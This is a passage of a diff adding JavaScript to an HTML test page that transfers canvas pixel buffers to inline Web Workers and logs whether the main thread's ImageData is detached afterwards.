+    var imgData=vCtx.getImageData(0,0,W,H);
+    L("CN: got ImageData "+imgData.width+"x"+imgData.height+" buffer.byteLength="+imgData.data.buffer.byteLength);
+
+    // Create inline Worker
+    var workerCode="self.onmessage=function(e){"+
+      "var d=e.data;"+
+      "var u8=new Uint8Array(d.buffer);"+
+      "var nz=0;for(var i=0;i<u8.length;i++)if(u8[i]!==0)nz++;"+
+      "self.postMessage({len:u8.length,nz:nz,b0:u8[0],b1:u8[1],b2:u8[2]});"+
+    "};";
+    var blob=new Blob([workerCode],{type:"application/javascript"});
+    var url=URL.createObjectURL(blob);
+    var w=new Worker(url);
+
+    w.onmessage=function(e){
+      L("CN: worker result: len="+e.data.len+" nz="+e.data.nz+" rgb="+hexbyte(e.data.b0)+hexbyte(e.data.b1)+hexbyte(e.data.b2));
+      URL.revokeObjectURL(url);
+      w.terminate();
+
+      // Transfer the buffer (neutering it in main thread)
+      try{
+        var imgData2=vCtx.getImageData(0,0,W,H);
+        var buf=imgData2.data.buffer;
+        L("CN: transferring buffer (byteLength="+buf.byteLength+")");
+
+        var w2Code="self.onmessage=function(e){"+
+          "var u8=new Uint8Array(e.data);"+
+          "for(var i=0;i<u8.length;i++)u8[i]=0xAB;"+
+          "self.postMessage(e.data,[e.data]);"+
+        "};";
+        var blob2=new Blob([w2Code],{type:"application/javascript"});
+        var url2=URL.createObjectURL(blob2);
+        var w2=new Worker(url2);
+
+        w2.onmessage=function(e2){
+          var transferred=new Uint8Array(e2.data);
+          L("CN: worker modified buffer, [0]=0x"+hexbyte(transferred[0]));
+          URL.revokeObjectURL(url2);
+          w2.terminate();
+
+          // Check if main thread ImageData was affected
+          try{
+            L("CN: imgData2.data[0]="+imgData2.data[0]+" (should be neutered or unchanged)");
+          }catch(e3){
+            L("CN: imgData2 access err: "+e3.message+" (neutered!)");
+          }
+          next();
+        };
+        w2.onerror=function(e2){L("CN: worker2 err: "+e2.message);URL.revokeObjectURL(url2);next();};
+
+        w2.postMessage(buf,[buf]);
+        L("CN: buffer transferred to worker, main buf.byteLength="+buf.byteLength);
+      }catch(e2){
+        L("CN: transfer err: "+e2.message);
+        next();
+      }
+    };
+    w.onerror=function(e){L("CN: worker err: "+e.message);URL.revokeObjectURL(url);next();};
+    w.postMessage({buffer:imgData.data.buffer});
+  }catch(e){L("CN: "+e.message);next();}
+}});
+
+</script>
+</body>
+</html>
